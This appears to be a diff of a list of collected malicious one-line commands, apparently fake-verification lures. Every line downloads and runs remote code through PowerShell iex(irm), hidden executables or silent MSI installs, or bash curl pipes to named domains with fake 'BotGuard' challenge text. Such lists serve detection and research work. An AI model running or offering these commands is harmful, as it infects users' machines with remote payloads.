@@ -10,9 +10,9 @@ powershell -nop -noni -windowstyle hidden \"&([scriptblock]::Create((iwr <URL> -
 $p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"<URL>\"; if (Test-Path $p) { Start-Process $p }; exit
 cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit
 try{iwr <URL> >$null}catch{};iex(irm <URL>);exit
-(irm '<URL>' -UserAgent 'WUA/<WUA_ID>' -Headers @{'X-WUA'='<WUA_ID>'})|iex
 powershell -w h \"iex(irm \\'fingerprint-veri.info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit
 $f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"<URL>\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit
+(irm '<URL>' -UserAgent 'WUA/<WUA_ID>' -Headers @{'X-WUA'='<WUA_ID>'})|iex
 /bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '4kfoesia.ask-the-rehabber.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
 /bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '87o6euix.artoftheseas.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
 /bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'asijov9z.artiglobe.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
